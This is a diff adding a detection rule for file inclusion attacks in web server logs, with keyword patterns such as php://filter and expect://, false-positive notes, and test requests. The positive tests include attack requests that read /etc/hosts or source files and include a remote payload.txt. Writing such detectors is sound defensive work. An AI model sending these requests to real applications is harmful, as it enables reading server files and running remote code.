@@ -1,0 +1,52 @@
+title: Local or Remote File Inclusion
+id: 5f1a2b30-0008-4c00-9a01-soc0000000008
+status: stable
+description: Coercing an application into including an attacker-controlled resource.
+references:
+  - https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/07-Input_Validation_Testing/11.1-Testing_for_Local_File_Inclusion
+author: DaaneshB
+date: 2026/08/18
+logsource:
+  category: webserver
+detection:
+  keywords:
+    - "php://filter"
+    - "php://input"
+    - "file://"
+    - "data://text/plain"
+    - "expect://"
+    # Scoped to the parameter names actually used for inclusion, rather than a
+    # bare "=http://" -- that matched every OAuth redirect_uri on the internet.
+    - "page=http"
+    - "file=http"
+    - "include=http"
+    - "template=http"
+    - "path=http"
+    - "doc=http"
+  condition: keywords
+falsepositives:
+  - Applications with a legitimate ?page= or ?doc= parameter that accepts an
+    absolute URL, e.g. a documentation proxy.
+  - Link-preview services fetching a supplied URL.
+level: high
+tags:
+  - attack.t1190
+  - attack.ta0001
+x-soc-platform:
+  attack_class: file_inclusion
+  ports: [80, 8080, 443]
+  legacy_rule_names: {}
+  tests:
+    positive:
+      - "GET /index.php?page=php://filter/convert.base64-encode/resource=index HTTP/1.1"
+      - "GET /load?f=file:///etc/hosts HTTP/1.1"
+      - "GET /index.php?page=http://198.51.100.5/payload.txt HTTP/1.1"
+      - "GET /i?p=data://text/plain,hello HTTP/1.1"
+    negative:
+      - "GET /index.html HTTP/1.1"
+      - "GET /api/files HTTP/1.1"
+      - "POST /api/upload HTTP/1.1"
+      - "GET /docs/php-manual HTTP/1.1"
+      # Fired against the original bare "=http://" pattern.
+      - "GET /oauth/authorize?redirect_uri=https://app.example.com/cb HTTP/1.1"
+      - "GET /preview?target=https://news.example.com/article HTTP/1.1"
